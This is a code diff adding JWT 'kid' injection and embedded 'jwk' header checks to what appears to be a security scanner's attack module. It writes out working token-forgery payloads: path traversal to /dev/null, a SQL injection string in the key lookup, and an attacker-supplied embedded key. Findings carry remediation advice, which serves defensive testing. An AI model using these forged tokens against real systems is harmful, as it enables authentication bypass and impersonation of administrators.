@@ -302,6 +302,64 @@ class JWT(AttackModule):
                     tags=["jwt", "weak-secret"],
                 ))
                 break
+
+        # 4. kid (key id) injection: when the verifier derives the signing key
+        # from the `kid` header, the value is attacker-controlled — path
+        # traversal to a file with known (empty) contents, or SQL injection in
+        # the key-lookup query. Each forged token is signed with the secret the
+        # payload forces the verifier to use.
+        alg = str(header.get("alg", ""))
+        if alg.upper().startswith("HS"):
+            kid_attacks = [
+                ("../../../../../../dev/null", "", "kid path traversal to /dev/null (empty key)"),
+                ("../../dev/null", "", "kid relative traversal to /dev/null (empty key)"),
+                ("/dev/null", "", "kid absolute path to /dev/null (empty key)"),
+                ("x' UNION SELECT 'secret'--", "secret", "SQL injection in the kid key lookup"),
+                ("null", "", "kid 'null' resolved to an empty key"),
+            ]
+            for kid, secret, why in kid_attacks:
+                forged = _jwt_sign({"alg": alg, "typ": "JWT", "kid": kid},
+                                   admin_payload, secret)
+                if self._accepted(ctx, oracle, forged):
+                    findings.append(Finding(
+                        title=f"JWT kid injection — {why} (confirmed)",
+                        severity="critical",
+                        category="identification-and-authentication",
+                        endpoint=oracle,
+                        description=(
+                            f"A token whose `kid` is `{kid}` was accepted when signed "
+                            f"with the forced key — the verifier trusts attacker-controlled "
+                            "key identifiers, allowing arbitrary token forgery."
+                        ),
+                        remediation="Resolve `kid` against a fixed allow-list of key ids; never use it as a filesystem path or SQL value.",
+                        evidence=Evidence(method="GET", url=oracle, status=200,
+                                          response_headers={}, response_body="accepted"),
+                        tags=["jwt", "kid-injection"],
+                    ))
+                    break
+
+            # 5. jwk header injection: embed our own key in the token and hope
+            # the verifier trusts the embedded JWK (CVE-2018-0114 class).
+            embedded = "zeroday-embedded-jwk"
+            jwk_header = {"alg": "HS256", "typ": "JWT",
+                          "jwk": {"kty": "oct", "k": _b64url_encode(embedded.encode())}}
+            forged = _jwt_sign(jwk_header, admin_payload, embedded)
+            if self._accepted(ctx, oracle, forged):
+                findings.append(Finding(
+                    title="JWT jwk header injection — embedded key trusted (confirmed)",
+                    severity="critical",
+                    category="identification-and-authentication",
+                    endpoint=oracle,
+                    description=(
+                        "A token carrying an attacker-supplied `jwk` header was verified "
+                        "with that embedded key — the verifier trusts keys delivered inside "
+                        "the token itself, allowing arbitrary token forgery."
+                    ),
+                    remediation="Never use the token's `jwk` header as the verification key; resolve keys server-side only.",
+                    evidence=Evidence(method="GET", url=oracle, status=200,
+                                      response_headers={}, response_body="accepted"),
+                    tags=["jwt", "jwk-injection"],
+                ))
         return findings
 
     @staticmethod
